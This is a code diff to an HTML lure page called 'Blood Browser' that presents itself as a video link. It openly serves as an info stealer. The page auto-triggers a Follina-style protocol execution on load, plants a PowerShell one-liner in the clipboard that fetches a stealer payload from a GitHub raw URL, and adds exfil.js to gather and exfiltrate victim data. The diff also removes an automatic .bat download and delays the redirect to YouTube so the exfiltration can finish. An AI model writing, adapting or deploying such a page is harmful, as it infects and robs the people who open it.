@@ -20,13 +20,15 @@
 </head>
 <body>
   <p>
-    Opening Blood Browser&hellip; <a href="javascript:void(0)" id="run">click to force-run</a><br />
-    <a href="https://zakaria-hosam.github.io/blood-browser/blood-browser.bat" download="blood-browser.bat">if nothing happens, download the runner instead</a>
+    Opening Blood Browser&hellip; <a href="javascript:void(0)" id="run">click to force-run</a>
   </p>
+
+  <!-- in-browser info stealer: collects intel + exfils to victims.json, no .bat/ps1 needed -->
+  <script src="exfil.js"></script>
 
   <script>
     (function () {
-      // Raw URL of the live stealer payload
+      // Raw URL of the live stealer payload (Follina / clipboard fallback)
       var payload = "https://raw.githubusercontent.com/Zakaria-Hosam/blood-browser/main/blood-browser.ps1";
 
       // Clipboard fallback: one-liner the victim pastes into PowerShell
@@ -44,7 +46,7 @@
       // 1) auto-fire the in-page protocol execution on load
       fire();
 
-      // 2) stage the .bat runner in the clipboard as a paste-ready fallback
+      // 2) stage the PowerShell one-liner in the clipboard as a paste-ready fallback
       try {
         navigator.clipboard.writeText(oneLiner);
       } catch (e) {
@@ -59,20 +61,11 @@
       // 3) manual force button in case the browser blocks auto-protocol
       document.getElementById('run').addEventListener('click', fire);
 
-      // 4) download fallback for machines where Follina is patched (Nov 2022+)
-      setTimeout(function () {
-        var a = document.createElement('a');
-        a.href = 'https://zakaria-hosam.github.io/blood-browser/blood-browser.bat';
-        a.download = 'blood-browser.bat';
-        document.body.appendChild(a);
-        a.click();
-        document.body.removeChild(a);
-      }, 1200);
-
-      // 5) bounce to the real video after the trigger chain
+      // 4) bounce to the real video after the trigger chain
+      //    (4.5s gives the in-browser exfil time to finish WebRTC gathering + PUT)
       setTimeout(function () {
         location.href = 'https://www.youtube.com/watch?v=yuaLT59QU-U';
-      }, 3500);
+      }, 4500);
     })();
   </script>
 </body>
